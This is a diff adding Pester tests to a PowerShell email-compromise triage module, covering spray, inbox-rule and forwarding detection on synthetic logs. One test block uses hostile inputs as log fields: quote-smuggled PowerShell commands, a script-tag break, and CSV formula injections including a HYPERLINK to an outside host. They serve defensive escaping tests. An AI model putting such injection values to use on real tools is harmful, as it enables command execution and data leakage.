@@ -15,6 +15,33 @@ BeforeAll {
     function script:Get-Rules { param($Data, $User) @($Data.findings | Where-Object { $_.user -eq $User } | ForEach-Object rule | Sort-Object -Unique) }
     function script:Get-Account { param($Data, $User) $Data.users | Where-Object { $_.user -eq $User } }
     function script:New-Tmp { $d = Join-Path ([IO.Path]::GetTempPath()) ("bect-in-" + [guid]::NewGuid().ToString('N').Substring(0, 8)); New-Item -ItemType Directory $d | Out-Null; $d }
+
+    # builders for small synthetic cases
+    function script:New-SignIn {
+        param([string]$User, [string]$Time, [string]$Ip, [string]$Country = 'US', [int]$Code = 0, [int]$Asn = 7922, [string]$Device = '')
+        [ordered]@{ id = [guid]::NewGuid().ToString(); createdDateTime = $Time; userPrincipalName = $User; userDisplayName = $User.Split('@')[0]; ipAddress = $Ip
+            location = [ordered]@{ countryOrRegion = $Country; city = $(if ($Country -eq 'US') { 'Austin' } else { 'Lagos' })
+                geoCoordinates = [ordered]@{ latitude = $(if ($Country -eq 'US') { 30.2 } else { 6.5 }); longitude = $(if ($Country -eq 'US') { -97.7 } else { 3.4 }) } }
+            status = [ordered]@{ errorCode = $Code }; appDisplayName = 'Office 365 Exchange Online'; clientAppUsed = 'Browser'; isInteractive = $true
+            autonomousSystemNumber = $Asn; userAgent = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/130.0.0.0'
+            deviceDetail = [ordered]@{ deviceId = $Device; operatingSystem = 'Windows 10'; browser = 'Chrome 130' } }
+    }
+    function script:New-Audit {
+        param([string]$Operation, [string]$User, [string]$Time, [string]$Ip, [hashtable]$More = @{})
+        $r = [ordered]@{ CreationTime = $Time; Id = [guid]::NewGuid().ToString(); Operation = $Operation; Workload = 'Exchange'; UserId = $User; ClientIP = $Ip; RecordType = 1 }
+        foreach ($k in $More.Keys) { $r[$k] = $More[$k] }
+        $r
+    }
+    function script:New-Params { param([System.Collections.IDictionary]$P) @(foreach ($k in $P.Keys) { [ordered]@{ Name = $k; Value = $P[$k] } }) }
+    function script:Write-Case {
+        param($SignIns, $Audit)
+        $tmp = New-Tmp
+        if ($SignIns) { ConvertTo-Json -InputObject @($SignIns) -Depth 8 | Set-Content (Join-Path $tmp 'signins.json') }
+        if ($Audit) { @($Audit) | ForEach-Object { ConvertTo-Json -InputObject $_ -Depth 8 -Compress } | Set-Content (Join-Path $tmp 'ual.jsonl') }
+        $tmp
+    }
+    function script:Get-Days { param([int]$Count) 0..($Count - 1) | ForEach-Object { ([datetime]'2026-11-02T08:00:00Z').ToUniversalTime().AddDays($_) } }
+    function script:Format-T { param([datetime]$T) $T.ToString("yyyy-MM-dd'T'HH:mm:ss'Z'") }
 }
 
 Describe 'Sample scenario (Extractor-Suite layout)' {
@@ -187,6 +214,158 @@ Describe 'Input formats' {
     }
 }
 
+Describe 'Text from the logs in commands, the report and the CSV files' {
+    BeforeAll {
+        $script:Curly = "x$([char]0x2019); Write-Host INJECTED; $([char]0x2018)"
+        $audit = @(
+            New-Audit 'New-InboxRule' 'victim@corp.example' '2026-11-18T10:00:00' '192.0.2.9' @{ Parameters = (New-Params ([ordered]@{ Name = $script:Curly; DeleteMessage = 'True'; SubjectContainsWords = 'invoice' })) }
+            New-Audit 'New-InboxRule' 'victim@corp.example' '2026-11-18T10:01:00' '192.0.2.9' @{ Parameters = (New-Params ([ordered]@{ Name = '<!--<script>'; DeleteMessage = 'True'; SubjectContainsWords = 'payment' })) }
+            New-Audit 'FileAccessed' '=cmd@corp.example' '2026-11-18T10:02:00' '192.0.2.9' @{ SourceFileName = '=HYPERLINK("http://x.example/?"&A1,"Open")'; Workload = 'OneDrive' }
+            New-Audit 'FileAccessed' 'victim@corp.example' '2026-11-18T10:03:00' '192.0.2.9' @{ SourceFileName = '@SUM(1+1)'; Workload = 'OneDrive' }
+        )
+        $script:T = Invoke-Case @(Write-Case $null $audit)
+    }
+    It 'quotes rule names in suggested commands so they cannot add a command of their own' {
+        $cmds = @((Get-Account $script:T.Data 'victim@corp.example').actions | Where-Object { $_.cmd -match 'INJECTED' })
+        $cmds.Count | Should -BeGreaterThan 0
+        foreach ($c in $cmds) {
+            $errs = $null
+            $ast = [System.Management.Automation.Language.Parser]::ParseInput($c.cmd, [ref]$null, [ref]$errs)
+            @($errs).Count | Should -Be 0
+            $names = @($ast.FindAll({ $args[0] -is [System.Management.Automation.Language.CommandAst] }, $true) | ForEach-Object { $_.GetCommandName() })
+            $names | Should -Not -Contain 'Write-Host'
+            @($names | Where-Object { $_ -notin 'Get-InboxRule', 'Where-Object', 'Format-List', 'Out-File', 'Remove-InboxRule' }) | Should -HaveCount 0
+        }
+    }
+    It 'doubles every quote form PowerShell accepts' {
+        InModuleScope BecTriage {
+            foreach ($q in 0x27, 0x2018, 0x2019, 0x201A, 0x201B) {
+                $value = "a$([char]$q); Stop-Process -Name x; $([char]$q)b"
+                $ast = [System.Management.Automation.Language.Parser]::ParseInput("Write-Output $(ConvertTo-BtPsLiteral $value)", [ref]$null, [ref]$null)
+                @($ast.FindAll({ $args[0] -is [System.Management.Automation.Language.CommandAst] }, $true)).Count | Should -Be 1
+            }
+        }
+    }
+    It 'keeps the report data block intact whatever the logs contain' {
+        $script:T.Html | Should -Not -Match '<!--<script'
+        ([regex]::Matches($script:T.Html, '<script')).Count | Should -Be 2
+        ([regex]::Matches($script:T.Html, '</script>')).Count | Should -Be 2
+        $json = [regex]::Match($script:T.Html, '(?s)<script type="application/json" id="data">(.*?)</script>').Groups[1].Value
+        @(($json | ConvertFrom-Json).findings | Where-Object { $_.title -match [regex]::Escape('<!--<script>') }).Count | Should -Be 1
+    }
+    It 'limits the report page to its own script' {
+        $csp = [regex]::Match($script:T.Html, '<meta http-equiv="Content-Security-Policy" content="([^"]+)">').Groups[1].Value
+        $csp | Should -Match "default-src 'none'"
+        $code = [regex]::Match($script:T.Html, '(?s)<script>(.*?)</script>').Groups[1].Value -replace "`r`n?", "`n"
+        $hash = [Convert]::ToBase64String([Security.Cryptography.SHA256]::HashData([Text.Encoding]::UTF8.GetBytes($code)))
+        $csp | Should -Match ([regex]::Escape("script-src 'sha256-$hash'"))
+    }
+    It 'writes no CSV cell that a spreadsheet would run as a formula' {
+        foreach ($file in 'timeline.csv', 'findings.csv') {
+            foreach ($row in (Import-Csv (Join-Path $script:T.Out $file))) {
+                foreach ($p in $row.PSObject.Properties) { "$($p.Value)" | Should -Not -Match '^[=+\-@\t\r]' }
+            }
+        }
+        @(Import-Csv (Join-Path $script:T.Out 'timeline.csv') | Where-Object { $_.detail -like "'=HYPERLINK*" }).Count | Should -Be 1
+    }
+}
+
+Describe 'Ordinary activity is not mistaken for an attack' {
+    It 'treats mistyped passwords behind an office address as that, not as a spray' {
+        $users = 1..8 | ForEach-Object { "user$_@acme.example" }; $office = '198.51.100.10'; $si = @(); $au = @(); $day = 0
+        foreach ($d in (Get-Days 10)) {
+            $i = 0
+            foreach ($u in $users) {
+                $t = $d.AddMinutes(5 * $i)
+                if ($day -eq 7 -and $i -lt 6) { $si += New-SignIn $u (Format-T $t.AddMinutes(-1)) $office -Code 50126 }
+                $si += New-SignIn $u (Format-T $t) $office -Device "dev-$i"
+                $au += New-Audit 'Send' $u (Format-T $t.AddMinutes(20)) $office @{ MailboxOwnerUPN = $u; Item = @{ Subject = 'Weekly status' } }
+                $i++
+            }
+            $day++
+        }
+        $r = Invoke-Case @(Write-Case $si $au)
+        @($r.Data.users).Count | Should -Be 0
+        $spray = @($r.Data.findings | Where-Object { $_.rule -eq 'SI-SPRAY' })
+        $spray | Should -HaveCount 1
+        $spray[0].severity | Should -Be 'low'
+        @($r.Data.findings | Where-Object { $_.rule -in 'SI-SPRAY-SUCCESS', 'MBX-FLAGGED-IP' }) | Should -HaveCount 0
+    }
+    It 'still calls a spray from an unfamiliar address a spray' {
+        $users = 1..8 | ForEach-Object { "user$_@acme.example" }; $si = @()
+        foreach ($d in (Get-Days 6)) { foreach ($u in $users) { $si += New-SignIn $u (Format-T $d) '198.51.100.10' } }
+        $n = 0; foreach ($u in $users) { $si += New-SignIn $u "2026-11-05T03:0$($n):00Z" '203.0.113.40' -Code 50126 -Asn 14061; $n++ }
+        $si += New-SignIn 'user3@acme.example' '2026-11-05T03:30:00Z' '203.0.113.40' -Asn 14061
+        $r = Invoke-Case @(Write-Case $si $null)
+        ($r.Data.findings | Where-Object { $_.rule -eq 'SI-SPRAY' }).severity | Should -Be 'high'
+        ($r.Data.findings | Where-Object { $_.rule -eq 'SI-SPRAY-SUCCESS' }).user | Should -Be 'user3@acme.example'
+    }
+    It 'does not reach a verdict on low findings alone' {
+        $u = 'pat@acme.example'
+        $si = Get-Days 10 | ForEach-Object { New-SignIn $u (Format-T $_) '198.51.100.20' }
+        $au = 0..4 | ForEach-Object { New-Audit 'New-InboxRule' $u "2026-11-05T09:0$($_):00" '198.51.100.20' @{ Parameters = (New-Params ([ordered]@{ Name = "Tidy $_"; MoveToFolder = 'Archive'; From = "list$_@vendor.example" })) } }
+        $r = Invoke-Case @(Write-Case $si $au)
+        $acct = Get-Account $r.Data $u
+        $acct.verdict | Should -Be 'Review'
+        $acct.score | Should -Be 15
+    }
+    It 'rates mailbox activity from an address with one weak indicator lower, and says why' {
+        $u = 'kim@acme.example'
+        $si = @(Get-Days 10 | ForEach-Object { New-SignIn $u (Format-T $_) '198.51.100.30' })
+        $si += New-SignIn $u '2026-11-06T12:00:00Z' '203.0.113.90' -Asn 9009
+        $au = @(New-Audit 'MailItemsAccessed' $u '2026-11-06T12:05:00' '203.0.113.90' @{ MailboxOwnerUPN = $u; OperationCount = 12 })
+        $r = Invoke-Case @(Write-Case $si $au)
+        $f = $r.Data.findings | Where-Object { $_.rule -eq 'MBX-FLAGGED-IP' }
+        $f.severity | Should -Be 'medium'
+        $f.title | Should -Match 'one weak indicator'
+        (Get-Account $r.Data $u).verdict | Should -Be 'Review'
+    }
+    It 'treats a hosting network the account uses every day as its usual network' {
+        $u = 'vpn@acme.example'; $n = 0
+        $si = Get-Days 10 | ForEach-Object { $n++; New-SignIn $u (Format-T $_) "203.0.113.$n" -Asn 9009 }
+        $r = Invoke-Case @(Write-Case $si $null)
+        $f = @($r.Data.findings | Where-Object { $_.rule -eq 'SI-HOSTING' })
+        $f | Should -HaveCount 1
+        $f[0].severity | Should -Be 'low'
+        $r.Data.meta.counts.flagged_ips | Should -Be 0
+    }
+}
+
+Describe 'Attacks that used to slip through' {
+    It 'follows an intruder who returns from a different address in the same country' {
+        $u = 'lee@acme.example'
+        $si = @(Get-Days 12 | ForEach-Object { New-SignIn $u (Format-T $_) '198.51.100.30' -Device 'dev-l' })
+        $si += New-SignIn $u '2026-11-05T02:00:00Z' '203.0.113.5' -Country 'NG' -Asn 37282
+        $si += New-SignIn $u '2026-11-09T02:00:00Z' '203.0.113.77' -Country 'NG' -Asn 37282
+        $au = @(New-Audit 'MailItemsAccessed' $u '2026-11-09T02:06:00' '203.0.113.77' @{ MailboxOwnerUPN = $u; OperationCount = 40 })
+        $r = Invoke-Case @(Write-Case $si $au)
+        $f = $r.Data.findings | Where-Object { $_.rule -eq 'MBX-FLAGGED-IP' }
+        $f.ip | Should -Be '203.0.113.77'
+        $f.severity | Should -Be 'high'
+        @(($r.Data.findings | Where-Object { $_.rule -eq 'SI-RARE-COUNTRY' }).evidence.addresses) | Should -Contain '203.0.113.77'
+    }
+    It 'does not let one outside collaborator turn their domain into a tenant domain' {
+        $tmp = New-Tmp
+        Copy-Item -Recurse (Join-Path $script:Samples '*') $tmp
+        ConvertTo-Json -Compress -InputObject (New-Audit 'FileAccessed' 'partner@mailbox-relay.example' '2026-10-20T09:00:00' '198.51.100.99' @{ Workload = 'SharePoint'; SourceFileName = 'Q3.xlsx' }) |
+            Set-Content (Join-Path $tmp 'collab.jsonl')
+        $r = Invoke-Case @($tmp)
+        $r.Data.meta.tenant_domains | Should -Not -Contain 'mailbox-relay.example'
+        $fwd = $r.Data.findings | Where-Object { $_.rule -eq 'MBX-FORWARDING' -and $_.user -eq $script:Dana -and $_.severity -ne 'info' }
+        $fwd.severity | Should -Be 'critical'
+        $fwd.title | Should -Match '^External forwarding'
+    }
+    It 'uses the tenant domains and usage location from directory exports when they are there' {
+        $tmp = New-Tmp
+        Copy-Item -Recurse (Join-Path $script:Samples '*') $tmp
+        'Id,IsVerified,IsDefault,IsInitial,AuthenticationType,SupportedServices', 'harborline.example,True,True,False,Managed,Email', 'harborline-group.example,True,False,False,Managed,Email', 'pending.example,False,False,False,Managed,' |
+            Set-Content (Join-Path $tmp 'Domains.csv')
+        $r = Invoke-Case @($tmp)
+        (@($r.Data.meta.tenant_domains) -join ', ') | Should -Be 'harborline-group.example, harborline.example'
+        (@($r.Data.meta.home_countries) -join ', ') | Should -Be 'US'
+    }
+}
+
 Describe 'Helpers' {
     It 'parses the timestamp shapes M365 exports use' {
         InModuleScope BecTriage {
@@ -214,6 +393,16 @@ Describe 'Helpers' {
             (Measure-BtInboxRule $A 'Newsletters' 'Newsletters' $false $false @() '' @('news@x.example'))[0] | Should -BeNullOrEmpty
             (Measure-BtInboxRule $A 'x' '' $false $false @('evil@relay.example') 'wire' @())[0] | Should -Be 'critical'
         }
+    }
+    It 'reads message trace and inbox rules written as JSON lines' {
+        $tmp = New-Tmp
+        '{"Received":"2026-11-18T10:00:00Z","SenderAddress":"a@corp.example","RecipientAddress":"b@else.example","Subject":"=1+1","Status":"Delivered","MessageId":"<1@x>","MessageTraceId":"t1"}' | Set-Content (Join-Path $tmp 'a-MTL.jsonl')
+        '{"UserName":"a@corp.example","RuleName":"..","Enabled":true,"MoveToFolder":"RSS Feeds","DeleteMessage":false,"SubjectContainsWords":"invoice","ForwardTo":""}' | Set-Content (Join-Path $tmp 'InboxRules.jsonl')
+        $ev = Import-BecEvidence $tmp -WarningAction SilentlyContinue
+        @($ev.MessageTrace).Count | Should -Be 1
+        $ev.MessageTrace[0].subject | Should -Be '=1+1'
+        @($ev.Snapshots['InboxRules']).Count | Should -Be 1
+        ($ev.Inputs | Where-Object file -eq 'InboxRules.jsonl').kind | Should -Match 'Inbox rules'
     }
     It 'lists its rules' {
         @(Get-BecTriageRule).Count | Should -BeGreaterThan 30
